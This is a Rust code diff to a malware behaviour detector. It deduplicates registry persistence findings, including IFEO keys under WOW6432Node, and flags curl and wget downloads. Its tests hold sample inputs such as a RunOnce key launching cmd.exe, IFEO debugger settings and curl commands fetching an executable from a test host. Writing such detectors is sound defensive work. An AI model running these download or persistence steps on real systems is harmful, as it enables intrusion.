@@ -150,17 +150,15 @@ fn persistence_keys(
             .pid
             .map(|pid| format!(" (pid {pid})"))
             .unwrap_or_default();
-        push(findings, seen, technique, title, format!("{detail}{pid}"));
+        let detail = format!("{detail}{pid}");
+        let key = persistence_key(technique, &detail);
+        push_with_key(findings, seen, technique, title, detail, key);
     }
     for change in registry_changed {
         if let Some((technique, title)) = classify_persistence_key(change) {
-            push(
-                findings,
-                seen,
-                technique,
-                title,
-                format!("{change} (snapshot)"),
-            );
+            let detail = format!("{change} (snapshot)");
+            let key = persistence_key(technique, &detail);
+            push_with_key(findings, seen, technique, title, detail, key);
         }
     }
 }
@@ -387,9 +385,12 @@ fn command_lines(
             && has_url(&lower);
         let downloads = certutil_download
             || (name == "bitsadmin.exe" && has_switch(&lower, "transfer"))
+            || ((name == "curl.exe" || name == "wget.exe") && has_url(&lower))
             || (is_powershell(&name)
                 && (has_powershell_alias(&lower, "iwr")
                     || has_powershell_alias(&lower, "irm")
+                    || has_powershell_alias(&lower, "curl")
+                    || has_powershell_alias(&lower, "wget")
                     || [
                         "downloadstring",
                         "downloadfile",
@@ -805,10 +806,21 @@ fn push(
     title: &str,
     detail: String,
 ) {
+    push_with_key(findings, seen, technique, title, detail.clone(), detail);
+}
+
+fn push_with_key(
+    findings: &mut Vec<BehaviorFinding>,
+    seen: &mut HashSet<String>,
+    technique: &str,
+    title: &str,
+    detail: String,
+    key_detail: String,
+) {
     if findings.len() >= MAX_FINDINGS {
         return;
     }
-    let key = format!("{technique}\u{1f}{detail}");
+    let key = format!("{technique}\u{1f}{key_detail}");
     if !seen.insert(key) {
         return;
     }
@@ -824,6 +836,18 @@ fn push(
         title: title.to_string(),
         detail,
     });
+}
+
+/// Registry paths are case-insensitive, and IFEO is reflected into the
+/// `WOW6432Node` view, so both views of the same key share a dedupe key. The
+/// evidence text keeps the original path.
+fn persistence_key(technique: &str, detail: &str) -> String {
+    let lower = detail.to_ascii_lowercase();
+    if technique == "T1546.012" {
+        lower.replace("\\wow6432node\\", "\\")
+    } else {
+        lower
+    }
 }
 
 fn is_run_key(path: &str) -> bool {
@@ -1090,6 +1114,39 @@ mod tests {
     }
 
     #[test]
+    fn a_hkcu_run_once_snapshot_is_a_run_key() {
+        let changed = vec![
+            "HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce\\VCD = cmd.exe"
+                .to_string(),
+        ];
+
+        let findings = analyze(&[], None, &[], &changed, &[], &[]);
+
+        assert_eq!(techniques(&findings), vec!["T1547.001"]);
+        assert!(findings[0].detail.contains("(snapshot)"));
+    }
+
+    #[test]
+    fn a_wow6432node_ifeo_debugger_is_observed() {
+        let events = vec![
+            etw(
+                "registry-set",
+                9,
+                "HKLM\\SOFTWARE\\WOW6432Node\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\foo.exe\\Debugger",
+            ),
+            etw(
+                "registry-set",
+                9,
+                "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\foo.exe\\Debugger",
+            ),
+        ];
+
+        let findings = analyze(&[], None, &events, &[], &[], &[]);
+
+        assert_eq!(techniques(&findings), vec!["T1546.012"]);
+    }
+
+    #[test]
     fn an_office_parent_and_encoded_powershell_are_two_observations() {
         let processes = vec![
             process(10, 0, "WINWORD.EXE", None),
@@ -1199,6 +1256,40 @@ mod tests {
             vec![
                 "T1105", "T1105", "T1105", "T1140", "T1197", "T1047", "T1105", "T1105"
             ]
+        );
+    }
+
+    #[test]
+    fn curl_and_wget_downloads_are_observed() {
+        let processes = vec![
+            process(100, 0, "sample.exe", None),
+            process(
+                101,
+                100,
+                "powershell.exe",
+                Some("powershell -c \"curl http://example.test/a\""),
+            ),
+            process(
+                102,
+                100,
+                "powershell.exe",
+                Some("powershell -c \"wget http://example.test/b\""),
+            ),
+            process(
+                103,
+                100,
+                "curl.exe",
+                Some("curl.exe -L http://example.test/c -o c.exe"),
+            ),
+            process(104, 100, "wget.exe", Some("wget.exe http://example.test/d")),
+            process(105, 100, "curl.exe", Some("curl.exe --version")),
+        ];
+
+        let findings = analyze(&processes, Some(100), &[], &[], &[], &[]);
+
+        assert_eq!(
+            techniques(&findings),
+            vec!["T1105", "T1105", "T1105", "T1105"]
         );
     }
 
